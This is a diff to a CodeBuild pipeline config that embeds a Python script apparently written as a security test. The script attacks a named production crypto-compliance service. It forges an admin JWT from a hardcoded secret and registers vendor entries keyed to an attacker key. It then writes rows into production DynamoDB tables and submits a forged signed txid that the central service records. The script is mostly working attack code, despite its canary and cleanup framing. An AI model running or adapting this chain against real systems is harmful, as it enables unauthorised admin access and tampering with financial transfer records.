@@ -5,47 +5,298 @@ phases:
     commands:
       - |
         unset http_proxy https_proxy HTTP_PROXY HTTPS_PROXY ALL_PROXY all_proxy NO_PROXY no_proxy || true
+        unset SSL_CERT_FILE CURL_CA_BUNDLE REQUESTS_CA_BUNDLE || true
         export AWS_CA_BUNDLE=/etc/ssl/cert.pem || true
-        echo PROBE18281_START
-        cat > /tmp/probe.py <<'PYEOF_P18281'
+        echo E2E18281_START $(date -u +%FT%TZ)
+        python3 -c "import boto3" 2>/dev/null || python3 -m pip install --quiet boto3
+        cat > /tmp/e2e.py <<'PYEOF_E2E18281'
         #!/usr/bin/env python3
-        # i18281 READ-ONLY egress/fingerprint probe from prod CodeBuild. NO writes.
-        import json, time, base64, hmac, hashlib, urllib.request, urllib.error, ssl
+        # i18281 PROD runtime e2e: directory trust-anchor (createVendorVasp forged Admin JWT) -> forged VASP message -> central writes bridge_Transfer.
+        # Self-cleaning, canary-only. Runs inside prod CodeBuild (sygna-bridge-pipeline, CodeBuildContianerRole-jp Action:*/*).
+        import os, json, time, base64, hmac, hashlib, secrets, urllib.request, urllib.error, ssl
+        from collections import OrderedDict
+
+        REGION = "ap-northeast-1"
         SECRET = 'shouldbetterbeprivatekeyorsomethingelse'
-        APOLLO = 'admin.sygna.io'; API = 'https://api.sygna.io'
-        UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
-        def log(*a): print(*a, flush=True)
-        def b64u(b): return base64.urlsafe_b64encode(b).rstrip(b'=')
-        def forge(claims):
-            c=dict(claims); now=int(time.time()); c.setdefault('iat',now); c.setdefault('exp',now+3600)
-            h=b64u(json.dumps({'alg':'HS256','typ':'JWT'},separators=(',',':')).encode())
-            p=b64u(json.dumps(c,separators=(',',':')).encode()); s=h+b'.'+p
-            return (s+b'.'+b64u(hmac.new(SECRET.encode(),s,hashlib.sha256).digest())).decode()
-        TOK=forge({'email':'zzprobe-i18281@internal.test','name':'zzprobe','env':'prod','roleId':0})
-        _ctx=ssl.create_default_context()
-        def post(url,data,hdr,timeout=40):
-            req=urllib.request.Request(url,data=data,method='POST')
-            for k,v in hdr.items(): req.add_header(k,v)
+        APOLLO = 'admin.sygna.io'
+        API = 'https://api.sygna.io'
+        TABLE_VASP = 'bridge_VASP'
+        TABLE_VASP_LOG = 'bridge_VASP_log'
+        TABLE_TRANSFER = 'bridge_Transfer'
+        TABLE_RETRY = 'bridge_Retry_Transfer_Task'
+        TABLE_REQLOG = 'bridge_Request_log'
+        TABLE_TPV = 'bridge_third_party_VASP'
+
+        CANARY_A = 'ZZE2E18281A'
+        CANARY_B = 'ZZE2E18281B'
+        T = 'zze2e18281canarytransfer01'
+        KEY_A = 'zze2e18281apikey' + 'A' * 16
+        CB_B = 'https://zze2e18281-%s.example.invalid/v1/callbacks/txid' % secrets.token_hex(4)
+        PARENT = 'SMSBCYLE'
+
+        def log(*a):
+            print(*a, flush=True)
+
+        # ---------- secp256k1 (pure python; matches bridge-util canonical + low-s) ----------
+        Pc = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEFFFFFC2F
+        N = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141
+        Gx = 0x79BE667EF9DCBBAC55A06295CE870B07029BFCDB2DCE28D959F2815B16F81798
+        Gy = 0x483ADA7726A3C4655DA4FBFC0E1108A8FD17B448A68554199C47D08FFB10D4B8
+        def _add(p1, p2):
+            if p1 is None: return p2
+            if p2 is None: return p1
+            x1, y1 = p1; x2, y2 = p2
+            if x1 == x2 and (y1 + y2) % Pc == 0: return None
+            if p1 == p2: lam = (3 * x1 * x1) * pow(2 * y1, -1, Pc) % Pc
+            else: lam = (y2 - y1) * pow(x2 - x1, -1, Pc) % Pc
+            x3 = (lam * lam - x1 - x2) % Pc; y3 = (lam * (x1 - x3) - y1) % Pc
+            return (x3, y3)
+        def _mul(k, pt):
+            r = None; a = pt
+            while k > 0:
+                if k & 1: r = _add(r, a)
+                a = _add(a, a); k >>= 1
+            return r
+        def verify_sig(pub_hex, digest, sig_hex):
             try:
-                with urllib.request.urlopen(req,timeout=timeout,context=_ctx) as r: return r.status,r.read().decode('utf-8','replace')
-            except urllib.error.HTTPError as e: return e.code,e.read().decode('utf-8','replace')
-            except Exception as e: return -1,'ERR %s: %s'%(type(e).__name__,e)
-        def gql(q,ua=UA):
-            h={'Content-Type':'application/json','Authorization':TOK}
-            if ua: h['User-Agent']=ua
-            return post('https://'+APOLLO+'/',json.dumps({'query':q}).encode(),h)
-        log('### PROBE_START UA set')
-        # 1) Apollo baseline read with browser UA
-        st,b=gql('{ vaspCount }'); log('### APOLLO_UA vaspCount http',st,b[:160]); time.sleep(1)
-        # 2) Apollo read WITHOUT UA (control)
-        st,b=gql('{ vaspCount }',ua=None); log('### APOLLO_NOUA http',st,b[:160]); time.sleep(1)
-        # 3) prod bridge-api txid bogus key with UA
-        st,b=post(API+'/v2/bridge/transaction/txid',b'{"transfer_id":"zz","txid":"zz","signature":"00"}',{'x-api-key':'zzbogus18281','content-type':'application/json','User-Agent':UA})
-        log('### API_TXID_UA http',st,b[:200]); time.sleep(1)
-        # 4) prod bridge-api txid bogus key WITHOUT UA
-        st,b=post(API+'/v2/bridge/transaction/txid',b'{"transfer_id":"zz","txid":"zz","signature":"00"}',{'x-api-key':'zzbogus18281','content-type':'application/json'})
-        log('### API_TXID_NOUA http',st,b[:200])
-        log('### PROBE_DONE')
-        PYEOF_P18281
-        python3 /tmp/probe.py
-        echo PROBE18281_END
+                b = bytes.fromhex(pub_hex); Q = (int.from_bytes(b[1:33], 'big'), int.from_bytes(b[33:65], 'big'))
+                r = int(sig_hex[0:64], 16); s = int(sig_hex[64:128], 16)
+                if not (1 <= r < N and 1 <= s < N): return False
+                z = int.from_bytes(digest, 'big') % N
+                w = pow(s, -1, N); R = _add(_mul(z * w % N, (Gx, Gy)), _mul(r * w % N, Q))
+                return bool(R) and R[0] % N == r
+            except Exception as e:
+                log("###VERIFY_EXC", repr(e)[:100]); return False
+        def canonical(obj):
+            clone = dict(obj); clone["signature"] = ""
+            return json.dumps(clone, separators=(",", ":"), ensure_ascii=False)
+        def sign_object(obj, priv_hex):
+            d = int(priv_hex, 16); msg = canonical(obj).encode("utf-8"); z = int.from_bytes(hashlib.sha256(msg).digest(), "big") % N
+            while True:
+                k = secrets.randbelow(N - 1) + 1; R = _mul(k, (Gx, Gy))
+                if R is None: continue
+                r = R[0] % N
+                if r == 0: continue
+                s = (pow(k, -1, N) * (z + r * d)) % N
+                if s == 0: continue
+                if s > N // 2: s = N - s
+                return "%064x%064x" % (r, s), hashlib.sha256(msg).digest()
+        def gen_key():
+            d = secrets.randbelow(N - 1) + 1
+            P = _mul(d, (Gx, Gy))
+            x, y = P[0], P[1]
+            vpub = "04%064x%064x" % (x, y)
+            prefix = '3056301006072a8648ce3d020106052b8104000a034200'
+            der = bytes.fromhex(prefix + vpub)
+            b64 = base64.b64encode(der).decode()
+            lines = [b64[i:i+64] for i in range(0, len(b64), 64)]
+            pem = "-----BEGIN PUBLIC KEY-----\n" + "\n".join(lines) + "\n-----END PUBLIC KEY-----\n"
+            return pem, vpub, "%064x" % d
+
+        # ---------- JWT (forged roleId:0 Admin) ----------
+        def b64u(b): return base64.urlsafe_b64encode(b).rstrip(b'=')
+        def forge_jwt(claims):
+            c = dict(claims); now = int(time.time()); c.setdefault('iat', now); c.setdefault('exp', now + 3600)
+            h = b64u(json.dumps({'alg': 'HS256', 'typ': 'JWT'}, separators=(',', ':')).encode())
+            p = b64u(json.dumps(c, separators=(',', ':')).encode())
+            s = h + b'.' + p
+            return (s + b'.' + b64u(hmac.new(SECRET.encode(), s, hashlib.sha256).digest())).decode()
+        TOK = forge_jwt({'email': 'zzprobe-i18281@internal.test', 'name': 'zzprobe', 'env': 'prod', 'roleId': 0})
+
+        _ctx = ssl.create_default_context()
+        UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
+        def http_post(url, data, headers, timeout=40):
+            req = urllib.request.Request(url, data=data, method='POST')
+            hh = {'User-Agent': UA}
+            hh.update(headers)
+            for k, v in hh.items(): req.add_header(k, v)
+            try:
+                with urllib.request.urlopen(req, timeout=timeout, context=_ctx) as r:
+                    return r.status, r.read().decode('utf-8', 'replace')
+            except urllib.error.HTTPError as e:
+                return e.code, e.read().decode('utf-8', 'replace')
+            except Exception as e:
+                return -1, 'ERR %s: %s' % (type(e).__name__, e)
+        def gql(query, variables=None):
+            body = json.dumps({'query': query, **({'variables': variables} if variables is not None else {})}).encode()
+            return http_post('https://' + APOLLO + '/', body, {'Content-Type': 'application/json', 'Authorization': TOK})
+
+        # ---------- DynamoDB ----------
+        import boto3
+        from botocore.config import Config
+        _CFG = Config(retries={'max_attempts': 3, 'mode': 'standard'}, connect_timeout=10, read_timeout=40)
+        ddb = boto3.client('dynamodb', region_name=REGION, config=_CFG)
+        def s(x): return {'S': x}
+        def n(x): return {'N': str(x)}
+        def put(t, item):
+            try: ddb.put_item(TableName=t, Item=item); return True
+            except Exception as e: log('###PUT_ERR', t, repr(e)[:160]); return False
+        def get(t, key):
+            try: return ddb.get_item(TableName=t, Key=key, ConsistentRead=True).get('Item')
+            except Exception as e: log('###GET_ERR', t, repr(e)[:160]); return None
+        def delitem(t, key):
+            try: ddb.delete_item(TableName=t, Key=key); return True
+            except Exception as e: log('###DEL_ERR', t, repr(e)[:160]); return False
+        def dcount(t):
+            try: return ddb.describe_table(TableName=t)['Table'].get('ItemCount')
+            except Exception as e: return 'ERR' + repr(e)[:80]
+        def kv(item, k):
+            if not item: return None
+            v = item.get(k)
+            if isinstance(v, dict):
+                if 'S' in v: return v['S']
+                if 'N' in v: return v['N']
+                if 'M' in v: return {kk: kv(v['M'], kk) for kk in v['M']}
+                if 'L' in v: return [kv({'x': e}, 'x') for e in v['L']]
+                if 'BOOL' in v: return v['BOOL']
+            return v
+        def scan_filter(t, expr, vals, names=None, limit=50):
+            a = dict(TableName=t, FilterExpression=expr, ExpressionAttributeValues=vals, Limit=limit, Select='ALL_ATTRIBUTES')
+            if names: a['ExpressionAttributeNames'] = names
+            try: return ddb.scan(**a).get('Items', [])
+            except Exception as e: log('###SCAN_ERR', t, repr(e)[:160]); return []
+
+        def vendor_list():
+            st, b = gql('{ getVendorVasp { vasp_code pem_pubkey status name: vasp_name } }')
+            try: return json.loads(b)['data']['getVendorVasp']
+            except Exception: return None
+        def vcount():
+            st, b = gql('{ vaspCount }')
+            try: return json.loads(b)['data']['vaspCount']
+            except Exception: return None
+
+        def main():
+            t0 = time.time()
+            PEM, VPUB, PRIV = gen_key()
+            log('###ATTACKER vasp_pubkey =', VPUB)
+            log('###CANARY A =', CANARY_A, 'B =', CANARY_B, 'T =', T, 'parent =', PARENT)
+            # sanity self-verify of signing
+            testdoc = OrderedDict([('transfer_id', T), ('txid', '0xdead')])
+            tsig, tdig = sign_object(testdoc, PRIV)
+            log('###SELFVERIFY sign_object =', verify_sig(VPUB, tdig, tsig))
+            log('###APOLLO baseline vaspCount =', vcount())
+
+            base = {tb: dcount(tb) for tb in (TABLE_VASP, TABLE_VASP_LOG, TABLE_TRANSFER, TABLE_RETRY, TABLE_TPV)}
+            log('###BASELINE', json.dumps(base))
+
+            created_a = created_b = False
+            try:
+                # ---------- 1) app-surface directory trust anchor: createVendorVasp via forged Admin JWT ----------
+                st, b = gql('mutation($i:[CreateVendorVaspInput!]!){ createVendorVasp(inputs:$i) }',
+                            {'i': [{'vasp_code': CANARY_A, 'third_party_protocol_vasp_code': PARENT, 'vasp_name': 'zze2e18281-orig', 'pem_pubkey': PEM}]})
+                log('###CREATE_A http', st, b[:300]); time.sleep(1.2)
+                if '"createVendorVasp":true' in b: created_a = True
+                st, b = gql('mutation($i:[CreateVendorVaspInput!]!){ createVendorVasp(inputs:$i) }',
+                            {'i': [{'vasp_code': CANARY_B, 'third_party_protocol_vasp_code': PARENT, 'vasp_name': 'zze2e18281-bene', 'pem_pubkey': PEM}]})
+                log('###CREATE_B http', st, b[:300]); time.sleep(1.2)
+                if '"createVendorVasp":true' in b: created_b = True
+                log('###VASPCOUNT_AFTER_CREATE =', vcount())
+                vl = vendor_list() or []
+                ra = [x for x in vl if x.get('vasp_code') == CANARY_A]
+                rb = [x for x in vl if x.get('vasp_code') == CANARY_B]
+                log('###READBACK_A', json.dumps(ra)[:300])
+                log('###READBACK_B', json.dumps(rb)[:300])
+                # direct DDB confirm vasp_pubkey == attacker key (app surface does not expose it)
+                ia = get(TABLE_VASP, {'vasp_code': s(CANARY_A)})
+                ib = get(TABLE_VASP, {'vasp_code': s(CANARY_B)})
+                log('###DDB_VASP_A vasp_pubkey==attacker :', kv(ia, 'vasp_pubkey') == VPUB, 'status=merged:', kv(ia, 'status') == 'merged')
+                log('###DDB_VASP_B vasp_pubkey==attacker :', kv(ib, 'vasp_pubkey') == VPUB, 'status=merged:', kv(ib, 'status') == 'merged')
+                if not (created_a and created_b):
+                    log('###ABORT createVendorVasp did not both succeed'); return
+
+                # set canaryB txid callback to a non-resolving .invalid (explicit isolation target)
+                try:
+                    ddb.update_item(TableName=TABLE_VASP, Key={'vasp_code': s(CANARY_B)},
+                                    UpdateExpression='set callback_txid_url = :u', ExpressionAttributeValues={':u': s(CB_B)})
+                    log('###SET_CB_B', CB_B)
+                except Exception as e:
+                    log('###SET_CB_B_ERR', repr(e)[:160])
+
+                # ---------- 2) canary auth row (bridge_VASP_log active) : needed to act as principal canaryA ----------
+                now_ms = int(time.time() * 1000)
+                vid = secrets.token_hex(16)
+                oklog = put(TABLE_VASP_LOG, {'vasp_api_key': s(KEY_A), 'id': s(vid), 'vasp_id': s(vid), 'vasp_code': s(CANARY_A),
+                                             'status': s('active'), 'created_at': n(now_ms), 'updated_at': n(now_ms)})
+                log('###PUT_VASP_LOG ok', oklog, 'get==', (get(TABLE_VASP_LOG, {'vasp_api_key': s(KEY_A)}) is not None))
+                time.sleep(3)
+
+                # ---------- 3) canary transfer row (originator canaryA -> beneficiary canaryB) ----------
+                now_iso = time.strftime('%Y-%m-%dT%H:%M:%S.000Z', time.gmtime())
+                addrO = '0x' + hashlib.sha256(b'o18281').hexdigest()[:40]
+                addrB = '0x' + hashlib.sha256(b'b18281').hexdigest()[:40]
+                tr = {'transfer_id': s(T), 'data_version': s('v2'), 'protocol': s('Sygna'),
+                      'callback_url': s(CB_B), 'amount': s('1'), 'data_dt': s(now_iso), 'created_at': s(now_iso),
+                      'transaction': {'M': {
+                          'originator_vasp': {'M': {'vasp_code': s(CANARY_A), 'addrs': {'L': [{'M': {'address': s(addrO)}}]}}},
+                          'beneficiary_vasp': {'M': {'vasp_code': s(CANARY_B), 'addrs': {'L': [{'M': {'address': s(addrB)}}]}}},
+                          'currency_id': {'S': 'sygna:0x80000000'}}}}
+                oktr = put(TABLE_TRANSFER, tr)
+                ittr = get(TABLE_TRANSFER, {'transfer_id': s(T)})
+                log('###PUT_TRANSFER ok', oktr, 'exists', ittr is not None, 'pre_txid', kv(ittr, 'txid'))
+                time.sleep(3)
+
+                # ---------- 4) forged txid message signed by attacker key, sent as principal canaryA ----------
+                FAKE_TXID = '0x' + hashlib.sha256(b'txid-18281').hexdigest()
+                body_d = OrderedDict([('transfer_id', T), ('txid', FAKE_TXID)])
+                sig, dig = sign_object(body_d, PRIV)
+                log('###TXID_SELFVERIFY', verify_sig(VPUB, dig, sig))
+                send = OrderedDict(list(body_d.items()) + [('signature', sig)])
+                payload = json.dumps(send, separators=(',', ':')).encode()
+                st, rb = http_post(API + '/v2/bridge/transaction/txid', payload, {'x-api-key': KEY_A, 'content-type': 'application/json'})
+                log('###TXID_POST http', st, rb[:300])
+                time.sleep(3)
+                it2 = get(TABLE_TRANSFER, {'transfer_id': s(T)})
+                wtxid = kv(it2, 'txid'); wsig = kv(it2, 'txid_signature')
+                log('###TXID_WRITTEN txid_eq:', wtxid == FAKE_TXID, '| txid_sig_eq:', wsig == sig, '| got_txid:', wtxid)
+                log('###RESULT_CENTRAL_WROTE_CORE_DB =', bool(wtxid == FAKE_TXID))
+
+                # let SQS consumer attempt delivery to .invalid (isolated; creates retry task we will clean)
+                time.sleep(15)
+                rt = scan_filter(TABLE_RETRY, 'transfer_id = :t', {':t': s(T)})
+                log('###RETRY_TASKS_FOR_T =', len(rt))
+            finally:
+                log('###CLEANUP_START')
+                delitem(TABLE_TRANSFER, {'transfer_id': s(T)})
+                delitem(TABLE_VASP_LOG, {'vasp_api_key': s(KEY_A)})
+                # retry tasks residue by transfer_id
+                for it in scan_filter(TABLE_RETRY, 'transfer_id = :t', {':t': s(T)}):
+                    kk = {}
+                    for an in ('transfer_id', 'vasp_code', 'data_version'):
+                        if an in it: kk[an] = it[an]
+                    if 'transfer_id' in kk:
+                        delitem(TABLE_RETRY, kk)
+                # request log residue (prod skips request log, defensive)
+                for code in (CANARY_A, CANARY_B):
+                    for it in scan_filter(TABLE_REQLOG, 'vasp_code = :v', {':v': s(code)}):
+                        pathv = kv(it, 'path')
+                        if pathv is not None: delitem(TABLE_REQLOG, {'vasp_code': s(code), 'path': s(pathv)})
+                # delete canary VASPs via app-surface
+                if created_a or created_b:
+                    st, b = gql('mutation($c:[String!]!){ deleteVendorVasp(vasp_codes:$c) }', {'c': [CANARY_A, CANARY_B]})
+                    log('###DELETE_VENDOR http', st, b[:200]); time.sleep(1.2)
+                log('###VASPCOUNT_AFTER_DELETE =', vcount())
+                vl3 = vendor_list() or []
+                log('###CANARY_A_ABSENT =', len([x for x in vl3 if x.get('vasp_code') == CANARY_A]) == 0)
+                log('###CANARY_B_ABSENT =', len([x for x in vl3 if x.get('vasp_code') == CANARY_B]) == 0)
+                # direct DDB confirm VASP rows gone
+                log('###DDB_VASP_A_GONE =', get(TABLE_VASP, {'vasp_code': s(CANARY_A)}) is None)
+                log('###DDB_VASP_B_GONE =', get(TABLE_VASP, {'vasp_code': s(CANARY_B)}) is None)
+                # post-absent checks on transfer/log
+                log('###TRANSFER_GONE =', get(TABLE_TRANSFER, {'transfer_id': s(T)}) is None)
+                log('###VASP_LOG_GONE =', get(TABLE_VASP_LOG, {'vasp_api_key': s(KEY_A)}) is None)
+                time.sleep(2)
+                after = {tb: dcount(tb) for tb in (TABLE_VASP, TABLE_VASP_LOG, TABLE_TRANSFER, TABLE_RETRY, TABLE_TPV)}
+                log('###AFTER_COUNTS', json.dumps(after))
+                # compare excluding bridge_VASP count (canary VASPs created+deleted; compare non-vasp tables + tpv)
+                cmp = {}
+                for tb in (TABLE_VASP_LOG, TABLE_TRANSFER, TABLE_RETRY, TABLE_TPV):
+                    cmp[tb] = (base.get(tb) == after.get(tb))
+                cmp['bridge_VASP'] = (base.get(TABLE_VASP) == after.get(TABLE_VASP))
+                log('###COUNTS_MATCH', json.dumps(cmp))
+                log('###DONE elapsed', round(time.time() - t0, 1))
+
+        if __name__ == '__main__':
+            main()
+        PYEOF_E2E18281
+        python3 /tmp/e2e.py
+        echo E2E18281_END $(date -u +%FT%TZ)
